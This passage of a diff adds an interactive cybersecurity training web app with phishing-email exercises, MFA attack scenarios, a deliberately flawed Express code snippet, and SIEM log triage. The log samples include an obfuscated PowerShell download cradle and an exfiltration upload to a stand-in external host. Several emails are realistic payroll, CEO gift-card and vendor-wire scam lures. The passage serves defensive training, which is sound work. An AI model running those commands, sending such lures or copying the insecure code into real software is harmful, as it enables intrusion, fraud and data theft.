@@ -1,0 +1,2635 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>SentinelLab — Interactive Cybersecurity Training</title>
+  <meta name="description" content="Hands-on cybersecurity training app with phishing simulation, password entropy lab, OWASP Top 10 sandbox, SIEM log triage, and readiness assessment." />
+  <script src="https://www.gstatic.com/antigravity/web/dev/tailwindcss.min.js"></script>
+  <style>
+    :root {
+      color-scheme: light dark;
+      --background: #f6f8fa;
+      --content: #ffffff;
+      --card: #ffffff;
+      --sidebar: #f0f3f6;
+      --border: #d0d7de;
+      --card-border: #e1e6eb;
+      --foreground: #1f2328;
+      --muted-foreground: #59636e;
+      --placeholder: #8c959f;
+      --code-foreground: #1f2328;
+      --primary: #0969da;
+      --primary-foreground: #ffffff;
+      --secondary: #f3f4f6;
+      --secondary-foreground: #1f2328;
+      --accent: #0969da;
+      --link: #0969da;
+      --success: #1a7f37;
+      --warning: #9a6700;
+      --error: #cf222e;
+      --chart-1: #0969da;
+      --chart-2: #1a7f37;
+      --chart-3: #bf8700;
+      --chart-4: #cf222e;
+      --chart-5: #0e8a6d;
+      --chart-6: #59636e;
+    }
+
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --background: #0d1117;
+        --content: #0f141b;
+        --card: #161b22;
+        --sidebar: #11161d;
+        --border: #30363d;
+        --card-border: #262c34;
+        --foreground: #e6edf3;
+        --muted-foreground: #8b949e;
+        --placeholder: #6e7681;
+        --code-foreground: #e6edf3;
+        --primary: #4493f8;
+        --primary-foreground: #0d1117;
+        --secondary: #21262d;
+        --secondary-foreground: #e6edf3;
+        --accent: #4493f8;
+        --link: #58a6ff;
+        --success: #3fb950;
+        --warning: #d29922;
+        --error: #f85149;
+        --chart-1: #4493f8;
+        --chart-2: #3fb950;
+        --chart-3: #d29922;
+        --chart-4: #f85149;
+        --chart-5: #2ea043;
+        --chart-6: #8b949e;
+      }
+    }
+
+    * { box-sizing: border-box; }
+    html, body { margin: 0; padding: 0; }
+    body {
+      font-family: ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+      font-size: 14px;
+      line-height: 1.5;
+      background: var(--background);
+      color: var(--foreground);
+      -webkit-font-smoothing: antialiased;
+    }
+
+    /* Semantic soft surfaces using color-mix for automatic light/dark adaptation */
+    .tint-primary {
+      background: color-mix(in srgb, var(--primary) 13%, transparent);
+      color: var(--primary);
+      border-color: color-mix(in srgb, var(--primary) 30%, transparent);
+    }
+    .tint-success {
+      background: color-mix(in srgb, var(--success) 13%, transparent);
+      color: var(--success);
+      border-color: color-mix(in srgb, var(--success) 32%, transparent);
+    }
+    .tint-warning {
+      background: color-mix(in srgb, var(--warning) 14%, transparent);
+      color: var(--warning);
+      border-color: color-mix(in srgb, var(--warning) 34%, transparent);
+    }
+    .tint-error {
+      background: color-mix(in srgb, var(--error) 13%, transparent);
+      color: var(--error);
+      border-color: color-mix(in srgb, var(--error) 32%, transparent);
+    }
+    .tint-muted {
+      background: color-mix(in srgb, var(--foreground) 6%, transparent);
+      color: var(--muted-foreground);
+      border-color: var(--card-border);
+    }
+    .surface-subtle {
+      background: color-mix(in srgb, var(--foreground) 4%, var(--card));
+    }
+    .surface-code {
+      background: color-mix(in srgb, var(--foreground) 5%, var(--content));
+      color: var(--code-foreground);
+    }
+    .hover-surface:hover {
+      background: color-mix(in srgb, var(--foreground) 6%, transparent);
+    }
+
+    .tab-strip {
+      scrollbar-width: none;
+    }
+    .tab-strip::-webkit-scrollbar {
+      display: none;
+    }
+
+    .btn-primary {
+      background: var(--primary);
+      color: var(--primary-foreground);
+      transition: opacity 0.15s ease, transform 0.1s ease;
+    }
+    .btn-primary:hover:not(:disabled) { opacity: 0.9; }
+    .btn-primary:active:not(:disabled) { transform: scale(0.985); }
+    .btn-primary:disabled { opacity: 0.45; cursor: not-allowed; }
+
+    .btn-secondary {
+      background: var(--secondary);
+      color: var(--secondary-foreground);
+      border: 1px solid var(--border);
+      transition: background 0.15s ease;
+    }
+    .btn-secondary:hover:not(:disabled) {
+      background: color-mix(in srgb, var(--foreground) 9%, var(--secondary));
+    }
+    .btn-secondary:disabled { opacity: 0.45; cursor: not-allowed; }
+
+    .focus-ring:focus-visible {
+      outline: 2px solid var(--primary);
+      outline-offset: 2px;
+    }
+
+    .clue-token {
+      cursor: pointer;
+      border-radius: 4px;
+      padding: 1px 4px;
+      border: 1px dashed color-mix(in srgb, var(--warning) 55%, transparent);
+      background: color-mix(in srgb, var(--warning) 8%, transparent);
+      transition: background 0.15s ease, border-color 0.15s ease;
+    }
+    .clue-token:hover {
+      background: color-mix(in srgb, var(--warning) 18%, transparent);
+    }
+    .clue-token.flagged {
+      border-style: solid;
+      border-color: var(--error);
+      background: color-mix(in srgb, var(--error) 16%, transparent);
+      color: var(--error);
+    }
+    .clue-token.revealed-ok {
+      border-style: solid;
+      border-color: var(--success);
+      background: color-mix(in srgb, var(--success) 16%, transparent);
+      color: var(--success);
+    }
+    .clue-token.revealed-miss {
+      border-style: solid;
+      border-color: var(--warning);
+      background: color-mix(in srgb, var(--warning) 20%, transparent);
+    }
+
+    .code-line {
+      display: flex;
+      gap: 12px;
+      padding: 3px 10px;
+      border-left: 3px solid transparent;
+      transition: background 0.12s ease;
+    }
+    .code-line.clickable { cursor: pointer; }
+    .code-line.clickable:hover {
+      background: color-mix(in srgb, var(--foreground) 6%, transparent);
+    }
+    .code-line.selected {
+      background: color-mix(in srgb, var(--warning) 14%, transparent);
+      border-left-color: var(--warning);
+    }
+    .code-line.hit {
+      background: color-mix(in srgb, var(--success) 14%, transparent);
+      border-left-color: var(--success);
+    }
+    .code-line.miss {
+      background: color-mix(in srgb, var(--error) 14%, transparent);
+      border-left-color: var(--error);
+    }
+
+    @keyframes fadeSlide {
+      from { opacity: 0; transform: translateY(4px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .view-enter { animation: fadeSlide 0.18s ease-out; }
+    .toast-enter { animation: fadeSlide 0.18s ease-out; }
+  </style>
+</head>
+<body class="bg-[var(--background)] text-[var(--foreground)] min-h-screen">
+  <!-- App Shell -->
+  <div id="app" class="min-h-screen flex flex-col">
+    <!-- Top Header -->
+    <header class="sticky top-0 z-30 bg-[var(--card)] border-b border-[var(--border)]">
+      <div class="max-w-7xl mx-auto px-4 sm:px-6">
+        <div class="h-14 flex items-center justify-between gap-3">
+          <div class="flex items-center gap-2.5 min-w-0">
+            <div class="w-8 h-8 rounded-lg flex items-center justify-center shrink-0 tint-primary border">
+              <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+                <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+                <path d="m9 12 2 2 4-4"/>
+              </svg>
+            </div>
+            <div class="min-w-0">
+              <div class="flex items-center gap-2">
+                <span class="font-semibold text-sm sm:text-base tracking-tight truncate">SentinelLab</span>
+                <span class="hidden sm:inline-block text-xs px-1.5 py-0.5 rounded border tint-muted">Training Suite</span>
+              </div>
+            </div>
+          </div>
+
+          <div class="flex items-center gap-2 sm:gap-4 shrink-0 text-xs">
+            <div class="hidden md:flex items-center gap-2 text-[var(--muted-foreground)]">
+              <span id="hdr-rank" class="font-medium text-[var(--foreground)]">Recruit</span>
+              <span aria-hidden="true">·</span>
+              <div class="w-24 h-1.5 rounded-full overflow-hidden bg-[var(--border)]">
+                <div id="hdr-rank-bar" class="h-full rounded-full transition-all duration-300" style="background: var(--primary); width: 0%;"></div>
+              </div>
+            </div>
+            <div class="flex items-center gap-1.5 px-2.5 py-1 rounded-md border border-[var(--card-border)] surface-subtle tabular-nums">
+              <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="var(--warning)" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+                <polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/>
+              </svg>
+              <span id="hdr-xp" class="font-semibold">0 XP</span>
+            </div>
+            <div class="hidden sm:flex items-center gap-1.5 px-2.5 py-1 rounded-md border border-[var(--card-border)] surface-subtle tabular-nums" title="Consecutive correct answers">
+              <span class="text-[var(--muted-foreground)]">Streak</span>
+              <span id="hdr-streak" class="font-semibold">0</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- Primary Navigation Strip -->
+        <nav id="main-nav" class="tab-strip flex items-center gap-1 overflow-x-auto pb-0 -mb-px" aria-label="Training modules"></nav>
+      </div>
+    </header>
+
+    <!-- Main View Container -->
+    <main id="main-content" class="flex-1 max-w-7xl w-full mx-auto px-4 sm:px-6 py-5 sm:py-6"></main>
+
+    <!-- Footer -->
+    <footer class="border-t border-[var(--border)] py-4 mt-8">
+      <div class="max-w-7xl mx-auto px-4 sm:px-6 flex flex-wrap items-center justify-between gap-2 text-xs text-[var(--muted-foreground)]">
+        <span>All labs run safely in an isolated client-side simulation. No real credentials or network calls are sent.</span>
+        <span id="ftr-progress" class="tabular-nums">0% overall mastery</span>
+      </div>
+    </footer>
+  </div>
+
+  <!-- Toast Container -->
+  <div id="toast-root" class="fixed bottom-4 right-4 left-4 sm:left-auto z-50 flex flex-col gap-2 pointer-events-none sm:max-w-sm"></div>
+
+  <!-- Inline Reset Confirm Modal -->
+  <div id="confirm-modal" class="fixed inset-0 z-50 hidden items-center justify-center p-4" style="background: rgba(0,0,0,0.45);">
+    <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl max-w-md w-full p-5 shadow-lg space-y-4">
+      <h2 class="text-base font-semibold">Reset all training progress?</h2>
+      <p class="text-sm text-[var(--muted-foreground)]">This clears your XP, completed phishing emails, OWASP labs, log triage flags, quiz history, and earned badges.</p>
+      <div class="flex items-center justify-end gap-2">
+        <button id="confirm-cancel" class="btn-secondary text-xs font-medium px-3 py-2 rounded-lg focus-ring">Cancel</button>
+        <button id="confirm-ok" class="text-xs font-medium px-3 py-2 rounded-lg focus-ring" style="background: var(--error); color: #fff;">Reset Progress</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+  (() => {
+    'use strict';
+
+    // =========================================================
+    // UTILITIES & SAFE DOM HELPERS
+    // =========================================================
+    const STORAGE_KEY = 'sentinellab_state_v1';
+
+    function escapeHtml(str) {
+      return String(str ?? '')
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
+    }
+
+    function clamp(n, min, max) {
+      return Math.max(min, Math.min(max, n));
+    }
+
+    function formatDuration(seconds) {
+      if (!isFinite(seconds) || seconds <= 0) return 'Instant';
+      if (seconds < 0.001) return '< 1 ms';
+      if (seconds < 1) return `${Math.round(seconds * 1000)} ms`;
+      if (seconds < 60) return `${seconds < 10 ? seconds.toFixed(1) : Math.round(seconds)} sec`;
+      const mins = seconds / 60;
+      if (mins < 60) return `${Math.round(mins)} min`;
+      const hrs = mins / 60;
+      if (hrs < 24) return `${Math.round(hrs)} hr`;
+      const days = hrs / 24;
+      if (days < 365) return `${Math.round(days)} days`;
+      const years = days / 365;
+      if (years < 1e3) return `${Math.round(years)} yrs`;
+      if (years < 1e6) return `${(years / 1e3).toFixed(1)}K yrs`;
+      if (years < 1e9) return `${(years / 1e6).toFixed(1)}M yrs`;
+      if (years < 1e12) return `${(years / 1e9).toFixed(1)}B yrs`;
+      return `${(years / 1e12).toFixed(1)}T+ yrs`;
+    }
+
+    function showToast(message, type = 'info') {
+      const root = document.getElementById('toast-root');
+      const el = document.createElement('div');
+      const tone = type === 'success' ? 'tint-success' : type === 'error' ? 'tint-error' : type === 'warning' ? 'tint-warning' : 'tint-primary';
+      el.className = `toast-enter pointer-events-auto bg-[var(--card)] border rounded-lg px-3.5 py-2.5 text-xs font-medium shadow-md flex items-center gap-2 ${tone}`;
+      el.innerHTML = `<span>${escapeHtml(message)}</span>`;
+      root.appendChild(el);
+      setTimeout(() => {
+        el.style.opacity = '0';
+        el.style.transition = 'opacity 0.2s ease';
+        setTimeout(() => el.remove(), 220);
+      }, 2800);
+    }
+
+    // Safe clipboard copy
+    function copyText(text, label = 'Copied to clipboard') {
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(text).then(
+          () => showToast(label, 'success'),
+          () => fallbackCopy(text, label)
+        );
+      } else {
+        fallbackCopy(text, label);
+      }
+    }
+    function fallbackCopy(text, label) {
+      try {
+        const ta = document.createElement('textarea');
+        ta.value = text;
+        ta.style.position = 'fixed';
+        ta.style.opacity = '0';
+        document.body.appendChild(ta);
+        ta.select();
+        document.execCommand('copy');
+        ta.remove();
+        showToast(label, 'success');
+      } catch {
+        showToast('Select and copy the text manually', 'warning');
+      }
+    }
+
+    // =========================================================
+    // TRAINING DATA
+    // =========================================================
+
+    const NAV_ITEMS = [
+      { id: 'overview', label: 'Overview', icon: 'home' },
+      { id: 'phishing', label: 'Phishing Lab', icon: 'mail' },
+      { id: 'auth', label: 'Auth Forge', icon: 'key' },
+      { id: 'owasp', label: 'OWASP Sandbox', icon: 'code' },
+      { id: 'siem', label: 'Log Triage', icon: 'activity' },
+      { id: 'quiz', label: 'Assessment', icon: 'check' },
+      { id: 'playbook', label: 'Playbook', icon: 'book' },
+    ];
+
+    const RANKS = [
+      { name: 'Recruit', minXp: 0 },
+      { name: 'SOC Trainee', minXp: 150 },
+      { name: 'Security Analyst', minXp: 400 },
+      { name: 'Incident Specialist', minXp: 750 },
+      { name: 'Defense Lead', minXp: 1150 },
+      { name: 'Security Architect', minXp: 1600 },
+    ];
+
+    // 1. PHISHING EMAILS
+    const PHISHING_EMAILS = [
+      {
+        id: 'ph1',
+        subject: 'URGENT: Action Required — Payroll Direct Deposit Suspended',
+        fromName: 'HR Payroll Support',
+        fromAddr: 'payroll-desk@acme-corp-verify.com',
+        toAddr: 'you@acmecorp.com',
+        time: '09:14 AM',
+        preview: 'Your bank routing details failed overnight verification...',
+        verdict: 'phishing',
+        difficulty: 'Foundations',
+        headers: {
+          'Return-Path': '<bounce-841@mail-relay-bulk.net>',
+          'Reply-To': 'hr.updates@proton-helpdesk.co',
+          'SPF': 'FAIL (ip 185.220.101.44 not authorized for acmecorp.com)',
+          'DKIM': 'NONE',
+          'DMARC': 'FAIL (policy=quarantine)',
+          'X-Originating-IP': '185.220.101.44',
+        },
+        bodyParts: [
+          { text: 'Dear Employee,\n\n' },
+          { clueId: 'c1', text: 'Your direct deposit has been temporarily SUSPENDED', reason: 'Artificial urgency designed to make you act before verifying.' },
+          { text: ' due to an overnight ACH routing audit. If you do not re-verify your banking credentials ' },
+          { clueId: 'c2', text: 'within 2 hours, your Friday paycheck will be delayed by 14 business days.', reason: 'Threat of financial loss + tight deadline is a classic social engineering lever.' },
+          { text: '\n\nPlease confirm your account immediately using the employee portal:\n' },
+          { link: true, clueId: 'c3', label: 'https://payroll.acmecorp.com/verify', href: 'http://acme-corp-verify.com/login?id=emp8821', reason: 'Hover URL reveals lookalike domain "acme-corp-verify.com" over unencrypted HTTP instead of acmecorp.com.' },
+          { text: '\n\nDo not reply to this email—tickets are auto-closed.\n\nRegards,\nHR Payroll Desk' },
+        ],
+        indicators: [
+          'Sender domain is acme-corp-verify.com (lookalike, not acmecorp.com).',
+          'SPF, DKIM, and DMARC all failed; Reply-To points to an unrelated external address.',
+          'Extreme urgency ("within 2 hours") coupled with paycheck delay threat.',
+          'Link text spoofs a legitimate URL while pointing to an HTTP credential harvester.',
+        ],
+        remediation: 'Never enter payroll or banking credentials from an email link. Report the message to Security and navigate directly to the bookmarked HR portal.',
+      },
+      {
+        id: 'ph2',
+        subject: 'Q4 Security Awareness Training — Completion Reminder',
+        fromName: 'Maya Chen (InfoSec)',
+        fromAddr: 'm.chen@acmecorp.com',
+        toAddr: 'engineering-all@acmecorp.com',
+        time: 'Yesterday',
+        preview: 'Hi team, quick reminder that the annual security refresher...',
+        verdict: 'safe',
+        difficulty: 'Foundations',
+        headers: {
+          'Return-Path': '<m.chen@acmecorp.com>',
+          'Reply-To': 'm.chen@acmecorp.com',
+          'SPF': 'PASS (acmecorp.com)',
+          'DKIM': 'PASS (selector=google2026)',
+          'DMARC': 'PASS',
+          'X-Originating-IP': '10.42.8.19 (Internal Workspace)',
+        },
+        bodyParts: [
+          { text: 'Hi team,\n\nQuick reminder that the annual security refresher course is due next Friday, Jan 8. It takes about 25 minutes.\n\n' },
+          { text: 'As always, you can launch it from Okta under the "KnowLearn" tile—we will never ask for your password over email.\n\nThanks,\nMaya Chen\nInformation Security Team' },
+        ],
+        indicators: [
+          'Originates from internal authenticated domain acmecorp.com.',
+          'SPF, DKIM, and DMARC all pass cleanly.',
+          'Directs you to open your existing Okta dashboard instead of embedding a suspicious link.',
+          'Reasonable deadline and no credential request or punitive threat.',
+        ],
+        remediation: 'Legitimate internal notice. Still good habit to access training via your SSO dashboard directly.',
+      },
+      {
+        id: 'ph3',
+        subject: 'Quick favor — are you at your desk?',
+        fromName: 'David Park (CEO)',
+        fromAddr: 'david.park.exec@gmail.com',
+        toAddr: 'you@acmecorp.com',
+        time: '10:42 AM',
+        preview: 'I am stepping into a board meeting and cannot take calls...',
+        verdict: 'phishing',
+        difficulty: 'Practitioner',
+        headers: {
+          'Return-Path': '<david.park.exec@gmail.com>',
+          'Reply-To': 'david.park.exec@gmail.com',
+          'SPF': 'PASS (gmail.com — NOT acmecorp.com)',
+          'DKIM': 'PASS (gmail.com)',
+          'DMARC': 'PASS (for gmail.com)',
+          'X-Originating-IP': '196.45.211.7',
+        },
+        bodyParts: [
+          { text: 'Hi,\n\n' },
+          { clueId: 'c1', text: 'I am stepping into a confidential board meeting and cannot take calls.', reason: 'Isolation tactic intended to stop you from verifying by phone or Slack.' },
+          { text: ' I need a quick favor for a client thank-you today. ' },
+          { clueId: 'c2', text: 'Can you purchase 6x $200 Apple gift cards and email me the redemption codes?', reason: 'Gift card / wire requests via email are a hallmark Business Email Compromise (BEC) attack.' },
+          { text: '\n\n' },
+          { clueId: 'c3', text: 'Please keep this strictly between us until Monday.', reason: 'Secrecy prevents peers or finance controls from catching the fraud.' },
+          { text: ' I will reimburse you from my executive expense account right after.\n\nSent from my iPhone\nDavid' },
+        ],
+        indicators: [
+          'Executive impersonation using a free personal Gmail address (SPF/DKIM pass for gmail.com does NOT mean it is your CEO!).',
+          'Demands secrecy and blocks out-of-band phone verification.',
+          'Requests untraceable gift card codes with promise of later reimbursement.',
+        ],
+        remediation: 'Verify any unusual financial or gift-card request through an independent channel (official Slack, internal directory phone number) and report the spoofed sender.',
+      },
+      {
+        id: 'ph4',
+        subject: 'Invoice #INV-2026-4419 — Updated ACH Wire Instructions',
+        fromName: 'Billing — Northstar Cloud',
+        fromAddr: 'ar@n0rthstar-cloud.io',
+        toAddr: 'finance@acmecorp.com',
+        time: '11:08 AM',
+        preview: 'Please find attached our revised December invoice with new...',
+        verdict: 'phishing',
+        difficulty: 'Practitioner',
+        headers: {
+          'Return-Path': '<ar@n0rthstar-cloud.io>',
+          'Reply-To': 'settlements@northstar-billing-us.com',
+          'SPF': 'PASS (n0rthstar-cloud.io)',
+          'DKIM': 'PASS (newly registered domain — 6 days old)',
+          'DMARC': 'NONE',
+          'X-Originating-IP': '91.214.124.88',
+        },
+        bodyParts: [
+          { text: 'Hello Accounts Payable,\n\nDue to our end-of-year treasury consolidation, ' },
+          { clueId: 'c1', text: 'please disregard our previous bank account on file and wire $48,250 to the updated routing number below.', reason: 'Unsolicited vendor bank-account change is the #1 high-value BEC vector.' },
+          { text: '\n\nReview the revised PDF invoice here:\n' },
+          { link: true, clueId: 'c2', label: 'INV-2026-4419_Revised.pdf', href: 'https://n0rthstar-cloud.io/doc/auth/view?t=9821', reason: 'Homoglyph domain uses numeral "0" instead of letter "o" (n0rthstar-cloud.io).' },
+          { text: '\n\nThank you for updating this before tomorrow’s cutoff.\nNorthstar Cloud Billing' },
+        ],
+        indicators: [
+          'Homoglyph lookalike domain ("n0rthstar" with digit zero instead of letter "o").',
+          'Reply-To mismatches sender domain and points to a different newly created domain.',
+          'Requests changing bank wire details purely over email without callback verification.',
+        ],
+        remediation: 'Always enforce dual-control callback verification using a pre-verified vendor phone number on file before altering ACH/wire details.',
+      },
+      {
+        id: 'ph5',
+        subject: 'New Sign-In Detected on Your GitHub Account',
+        fromName: 'GitHub',
+        fromAddr: 'noreply@github.com',
+        toAddr: 'you@acmecorp.com',
+        time: 'Yesterday',
+        preview: 'A new passkey sign-in occurred from Manila, PH on Chrome...',
+        verdict: 'safe',
+        difficulty: 'Practitioner',
+        headers: {
+          'Return-Path': '<noreply@github.com>',
+          'Reply-To': 'noreply@github.com',
+          'SPF': 'PASS (github.com)',
+          'DKIM': 'PASS (github.com)',
+          'DMARC': 'PASS (policy=reject)',
+          'X-Originating-IP': '140.82.112.4',
+        },
+        bodyParts: [
+          { text: 'Hey developer,\n\nWe noticed a new sign-in to your account from Chrome on Linux (Manila, PH) at 08:12 UTC.\n\nIf this was you, no action is needed. If you do not recognize this sign-in, review your active sessions in account settings:\n' },
+          { link: true, clueId: 'ok1', label: 'https://github.com/settings/sessions', href: 'https://github.com/settings/sessions', reason: 'Legitimate link matches display text and official github.com HTTPS domain.' },
+          { text: '\n\n— GitHub Security' },
+        ],
+        indicators: [
+          'Authentic sender domain with strict DMARC policy=reject passing.',
+          'Display URL and actual HTTPS destination URL match github.com exactly.',
+          'Calm, informational tone; invites you to check settings only if unrecognized.',
+        ],
+        remediation: 'If you recognize the sign-in, archive it. If you do NOT recognize the sign-in, go straight to github.com (via bookmark) and revoke the session immediately.',
+      },
+      {
+        id: 'ph6',
+        subject: 'MFA Sync Required: 3 Failed Authenticator Checks',
+        fromName: 'IT Identity Team',
+        fromAddr: 'sso-alerts@acmecorp-auth.help',
+        toAddr: 'you@acmecorp.com',
+        time: '12:03 PM',
+        preview: 'Your security token has drifted out of sync with Okta...',
+        verdict: 'suspicious',
+        difficulty: 'Advanced',
+        headers: {
+          'Return-Path': '<bounce@acmecorp-auth.help>',
+          'Reply-To': 'sso-alerts@acmecorp-auth.help',
+          'SPF': 'SOFTFAIL (~all)',
+          'DKIM': 'NONE',
+          'DMARC': 'NONE',
+          'X-Originating-IP': '45.134.26.112',
+        },
+        bodyParts: [
+          { text: 'Hi,\n\nOur identity monitor logged ' },
+          { clueId: 'c1', text: '3 failed TOTP sync attempts from your mobile device', reason: 'TOTP drift alerts are frequently spoofed to trick users into approving a fake re-enrollment.' },
+          { text: '. Before IT disables remote access, ' },
+          { clueId: 'c2', text: 'download the attached MFA_Reset_Helper.html file', reason: 'HTML email attachments often conceal local phishing login forms or token-theft scripts.' },
+          { text: ' and sign in once to re-sync your device token.\n\nIT Service Desk' },
+        ],
+        indicators: [
+          'Suspicious external `.help` TLD instead of official acmecorp.com.',
+          'SPF softfail and missing DKIM/DMARC signatures.',
+          'Attaching an `.html` file to re-authenticate is a common Adversary-in-the-Middle (AiTM) delivery trick.',
+        ],
+        remediation: 'Treat unexpected HTML attachment login prompts as malicious/suspicious. Quarantine the email and contact the IT Service Desk directly via internal chat.',
+      },
+    ];
+
+    // 2. MFA SCENARIOS
+    const MFA_SCENARIOS = [
+      {
+        id: 'mfa1',
+        attack: 'SIM Swapping Attack',
+        desc: 'An attacker socially engineers a mobile carrier to transfer your phone number to their SIM card.',
+        vulnerable: ['SMS OTP'],
+        resistant: ['TOTP App', 'FIDO2 Passkey'],
+        best: 'FIDO2 Passkey',
+        explain: 'SMS codes travel over telecom networks tied to phone numbers and are directly bypassed by SIM swapping. TOTP and FIDO2 keys are bound locally to your device/hardware.',
+      },
+      {
+        id: 'mfa2',
+        attack: 'Real-Time Phishing Proxy (AiTM)',
+        desc: 'A user enters their username, password, AND 6-digit code on a fake reverse-proxy login site that replays them instantly.',
+        vulnerable: ['SMS OTP', 'TOTP App', 'Push Approval'],
+        resistant: ['FIDO2 Passkey'],
+        best: 'FIDO2 Passkey',
+        explain: 'Only origin-bound cryptographic MFA (FIDO2 / WebAuthn / Passkeys) checks the real domain origin and mathematically refuses to sign a challenge for a lookalike site.',
+      },
+      {
+        id: 'mfa3',
+        attack: 'MFA Fatigue (Push Bombing)',
+        desc: 'Using a leaked password, an attacker sends 40 login approval notifications to a user’s phone at 2 AM until they tap "Approve".',
+        vulnerable: ['Push Approval'],
+        resistant: ['TOTP App', 'FIDO2 Passkey'],
+        best: 'FIDO2 Passkey',
+        explain: 'Simple "Approve/Deny" push prompts are vulnerable to fatigue attacks. Number-matching helps, and FIDO2 passkeys eliminate unsolicited push approvals entirely.',
+      },
+      {
+        id: 'mfa4',
+        attack: 'Credential Stuffing (Password Only)',
+        desc: 'Attackers test millions of username/password pairs leaked from an unrelated retail breach.',
+        vulnerable: ['Password Only'],
+        resistant: ['SMS OTP', 'TOTP App', 'Push Approval', 'FIDO2 Passkey'],
+        best: 'TOTP App',
+        explain: 'Even basic MFA dramatically cuts down automated credential stuffing. Combine unique passwords (password manager) with strong MFA—ideally Passkeys or TOTP.',
+      },
+    ];
+
+    // 3. OWASP SECRET REVIEW SNIPPET
+    const SECRET_CODE_LINES = [
+      { n: 1, code: "const express = require('express');", vuln: false },
+      { n: 2, code: "const crypto = require('crypto');", vuln: false },
+      { n: 3, code: "const app = express();", vuln: false },
+      { n: 4, code: "const DEBUG_MODE = true; // show full stack traces", vuln: true, reason: 'Exposing full stack traces and debug mode in production leaks framework versions, file paths, and internal logic (A05: Security Misconfiguration).' },
+      { n: 5, code: "const STRIPE_SECRET = 'sk_live_51Nx9Q2FakeDemoKey88aZ19';", vuln: true, reason: 'Hardcoded production secret committed to source control (A02/A05). Store secrets in a vault/environment variable and rotate immediately.' },
+      { n: 6, code: "app.use(express.json({ limit: '100kb' }));", vuln: false },
+      { n: 7, code: "app.post('/api/password-hash', (req, res) => {", vuln: false },
+      { n: 8, code: "  const hash = crypto.createHash('md5').update(req.body.pw).digest('hex');", vuln: true, reason: 'MD5 without salt is fast and broken for password storage (A02: Cryptographic Failures). Use Argon2id, scrypt, or bcrypt.' },
+      { n: 9, code: "  res.json({ ok: true, hashLength: hash.length });", vuln: false },
+      { n: 10, code: "});", vuln: false },
+      { n: 11, code: "app.use((err, req, res, _next) => {", vuln: false },
+      { n: 12, code: "  res.status(500).json({ error: DEBUG_MODE ? err.stack : 'Server error' });", vuln: false },
+      { n: 13, code: "});", vuln: false },
+    ];
+
+    // 4. SIEM LOG EVENTS
+    const SIEM_LOGS = [
+      { id: 'l1', ts: '02:11:04', sev: 'INFO', src: 'AUTH', host: 'vpn-gw-01', msg: 'User j.rivera authenticated via SSO (MFA=passkey) from 203.0.113.18', malicious: false },
+      { id: 'l2', ts: '02:13:19', sev: 'WARN', src: 'AUTH', host: 'vpn-gw-01', msg: '48 failed login attempts for user admin_svc from 185.199.108.92 in 14s', malicious: true, ioc: 'Brute-force / credential stuffing burst against a service account from external IP 185.199.108.92.' },
+      { id: 'l3', ts: '02:13:45', sev: 'INFO', src: 'HTTP', host: 'web-prod-02', msg: 'GET /healthz 200 OK (12ms) ua=kube-probe/1.30', malicious: false },
+      { id: 'l4', ts: '02:14:02', sev: 'CRITICAL', src: 'AUTH', host: 'idp-prod', msg: 'User a.santos login SUCCESS from 198.51.100.77 (Frankfurt) — prior session 9m ago in Manila, PH', malicious: true, ioc: 'Impossible travel login (Manila -> Frankfurt in 9 minutes) strongly suggests compromised session or credentials.' },
+      { id: 'l5', ts: '02:15:31', sev: 'INFO', src: 'DNS', host: 'dns-rec-01', msg: 'Query A api.github.com -> 140.82.112.6 (NOERROR)', malicious: false },
+      { id: 'l6', ts: '02:16:08', sev: 'CRITICAL', src: 'EDR', host: 'fin-ws-044', msg: 'powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA', malicious: true, ioc: 'Obfuscated hidden PowerShell download cradle (Base64 decodes to IEX New-Object Net.WebClient).' },
+      { id: 'l7', ts: '02:17:20', sev: 'WARN', src: 'HTTP', host: 'web-prod-02', msg: 'GET /assets/logo-old.png 404 Not Found ref=/about', malicious: false },
+      { id: 'l8', ts: '02:18:44', sev: 'WARN', src: 'DNS', host: 'fin-ws-044', msg: '312 TXT queries to *.b8f91c2a7e44.sync-telemetry-cdn.xyz (avg label len=54 chars)', malicious: true, ioc: 'High-entropy subdomain TXT bursts indicate DNS tunneling for covert C2 or data staging.' },
+      { id: 'l9', ts: '02:19:03', sev: 'INFO', src: 'EDR', host: 'dev-mbp-19', msg: 'git commit -m "fix invoice pagination" by user k.lee', malicious: false },
+      { id: 'l10', ts: '02:20:51', sev: 'CRITICAL', src: 'HTTP', host: 'backup-s3', msg: 'PUT https://ext-drop.storage-relay.biz/cust-dump-2026.tar.gz 200 OK (4.8 GB outbound from fin-ws-044)', malicious: true, ioc: 'Abnormal 4.8 GB archive upload to unknown external host — active data exfiltration.' },
+      { id: 'l11', ts: '02:21:15', sev: 'WARN', src: 'AUTH', host: 'db-replica-01', msg: 'Scheduled backup job svc_backup rotated Kerberos TGT successfully', malicious: false },
+      { id: 'l12', ts: '02:22:09', sev: 'INFO', src: 'HTTP', host: 'web-prod-02', msg: 'POST /api/v1/sessions/refresh 200 OK (38ms) user=m.chen', malicious: false },
+    ];
+
+    const CONTAINMENT_CORRECT_ORDER = [
+      'isolate',
+      'revoke',
+      'preserve',
+      'block',
+      'postmortem',
+    ];
+    const CONTAINMENT_STEPS = [
+      { id: 'revoke', label: 'Revoke compromised sessions, API keys & reset passwords' },
